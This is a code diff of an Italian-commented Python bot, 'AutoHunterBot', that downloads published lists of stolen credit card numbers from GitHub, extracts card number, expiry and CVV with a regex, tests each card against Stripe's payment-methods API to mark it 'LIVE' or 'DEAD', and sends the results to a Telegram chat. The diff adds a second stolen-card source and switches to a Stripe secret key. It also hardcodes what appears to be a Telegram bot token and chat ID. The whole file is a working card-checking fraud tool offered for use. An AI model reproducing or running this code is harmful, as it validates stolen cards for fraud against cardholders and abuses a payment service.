@@ -7,11 +7,12 @@ import threading
 import http.server
 
 # --- CONFIGURAZIONE TELEGRAM ---
-BOT_TOKEN = "9122433147:AAG4EDooPUGAswped3CaYyI-2WzhCY" # Il tuo token
-CHAT_ID = "9122433147" # Il tuo ID chat (numerico)
+BOT_TOKEN = "9122433147:AAG4EDooPUGAswped3CaYyI-2WzhCY" 
+CHAT_ID = "9122433147" 
 
-# --- CONFIGURAZIONE STRIPE ---
-STRIPE_KEY = "pk_test_TYooMQauvdEDq54NiTphI7jx"
+# --- CONFIGURAZIONE STRIPE (INSERISCI LA TUA API KEY QUI) ---
+# Vai su stripe.com -> Developers -> API Keys -> Copia la 'Secret Key' (sk_test_...)
+STRIPE_SECRET_KEY = "INSERISCI_QUI_LA_TUA_SK_TEST_KEY" 
 
 logging.basicConfig(level=logging.INFO, format='%(asctime)s - %(message)s')
 logger = logging.getLogger(__name__)
@@ -24,13 +25,12 @@ def keep_port_alive():
 
 class AutoHunterBot:
     def __init__(self):
-        # Usa SOLO il link che vuoi tu
         self.sources = [
-            "https://raw.githubusercontent.com/HACKERBABA0/CC-LIST/main/50K%20CC%20.txt"
+            "https://raw.githubusercontent.com/HACKERBABA0/CC-LIST/main/50K%20CC%20.txt",
+            "https://raw.githubusercontent.com/srevarun/CC_Checker-Python/master/list.txt"
         ]
         
     def fetch_cards_from_web(self):
-        """Scava nella lista specifica"""
         cards_found = []
         for url in self.sources:
             try:
@@ -39,24 +39,19 @@ class AutoHunterBot:
                 
                 if response.status_code == 200:
                     content = response.text
-                    # Cerca formato PAN|MM|YYYY|CVV o simili
                     found = re.findall(r'(\d{16})\|(\d{2})\|(\d{4})\|(\d{3})', content)
                     if found:
                         logger.info(f"✅ Lista attiva trovata! Fonte: {url}")
                         cards_found.extend(found)
-                        return cards_found 
             except Exception as e:
                 logger.error(f"Errore download da {url}: {e}")
-                
-        if not cards_found:
-            logger.warning("⚠️ Nessuna carta trovata nel file.")
         return cards_found
 
     def check_stripe_live(self, number, exp_month, exp_year, cvc):
         """Verifica reale con l'API di Stripe"""
         url = "https://api.stripe.com/v1/payment_methods"
         headers = {
-            "Authorization": f"Bearer {STRIPE_KEY}",
+            "Authorization": f"Bearer {STRIPE_SECRET_KEY}",
             "Content-Type": "application/x-www-form-urlencoded",
             "Stripe-Version": "2023-10-16"
         }
@@ -70,7 +65,6 @@ class AutoHunterBot:
         try:
             r = requests.post(url, headers=headers, data=data, timeout=8)
             res = r.json()
-            # Se la risposta contiene un ID pagamento, la carta è live
             if "id" in res and res["id"].startswith("pm_"):
                 return True, "LIVE ✅"
             return False, "DEAD ❌"
@@ -95,7 +89,7 @@ class AutoHunterBot:
             logger.error(f"Errore invio Telegram: {e}")
 
     def run_hunt(self):
-        logger.info("🤖 BOT AUTONOMO AVVIA TO! Scavo nella lista principale...")
+        logger.info("🤖 BOT AUTONOMO AVVIA TO! Scavo nelle liste...")
         while True:
             try:
                 new_cards = self.fetch_cards_from_web()
